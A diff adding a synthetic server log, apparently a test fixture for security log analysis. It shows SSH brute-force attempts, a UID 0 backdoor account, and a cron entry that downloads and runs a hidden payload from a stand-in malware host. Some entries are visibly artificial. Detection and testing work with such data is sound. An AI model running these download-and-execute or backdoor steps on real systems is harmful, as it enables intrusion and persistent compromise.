@@ -1,0 +1,26 @@
+May 14 08:01:22 server01 sshd[1234]: Failed password for root from 185.220.101.1 port 54321 ssh2
+May 14 08:01:25 server01 sshd[1235]: Failed password for root from 185.220.101.1 port 54322 ssh2
+May 14 08:01:27 server01 sshd[1236]: Failed password for admin from 185.220.101.1 port 54323 ssh2
+May 14 08:01:29 server01 sshd[1237]: Failed password for root from 185.220.101.1 port 54324 ssh2
+May 14 08:01:30 server01 sshd[1238]: Failed password for root from 185.220.101.1 port 54325 ssh2
+May 14 08:01:31 server01 sshd[1239]: Failed password for root from 185.220.101.1 port 54326 ssh2
+May 14 08:01:35 server01 sshd[1240]: Failed password for Invalid user testuser from 10.0.0.55 port 22 ssh2
+May 14 08:05:00 server01 sudo: jdoe : TTY=pts/0 ; PWD=/home/jdoe ; USER=root ; COMMAND=/bin/bash
+May 14 08:10:12 server01 sshd[2001]: Accepted password for jdoe from 192.168.1.100 port 45678 ssh2
+May 14 08:12:00 server01 useradd[3001]: new user: name=backdoor_user, UID=0, GID=0, home=/root
+May 14 08:15:00 server01 kernel: Out of memory: Kill process 4567 (apache2) score 900
+May 14 08:20:00 server01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.33.32.156 DST=10.0.0.1 DPT=22
+May 14 08:25:00 server01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.33.32.156 DST=10.0.0.1 DPT=3389
+May 14 08:30:00 server01 CRON[5001]: (root) CMD (/usr/bin/wget http://malware.evil-domain.ru/payload -O /tmp/.hidden && chmod +x /tmp/.hidden && /tmp/.hidden)
+May 14 08:35:00 server01 sshd[6001]: POSSIBLE BREAK-IN ATTEMPT from 185.220.101.1
+May 14 09:00:00 server01 sshd[7001]: Accepted publickey for svcadmin from 203.0.113.50 port 22 ssh2
+May 14 09:05:00 server01 sudo: svcadmin : TTY=pts/1 ; PWD=/ ; USER=root ; COMMAND=/bin/su
+May 14 09:10:00 server01 kernel: segfault at 0 ip 00007f1234 sp 00007fffffff error 4 in libc.so
+May 14 10:00:00 server01 sshd[8001]: Failed password for root from 192.0.2.1 port 12345 ssh2
+May 14 10:01:00 server01 sshd[8002]: Failed password for root from 192.0.2.1 port 12346 ssh2
+May 14 10:02:00 server01 sshd[8003]: Failed password for root from 192.0.2.1 port 12347 ssh2
+May 14 10:05:00 server01 passwd[9001]: password changed for jsmith
+May 14 10:10:00 server01 groupadd[9002]: group added to /etc/group: name=malicious_group, GID=9999
+May 14 11:00:00 server01 kernel: ransomware process detected by IDS
+May 14 11:05:00 server01 sshd[10001]: session opened for user root by (uid=0)
+May 14 12:00:00 server01 sshd[11001]: Accepted password for webadmin from 198.51.100.5 port 22345 ssh2
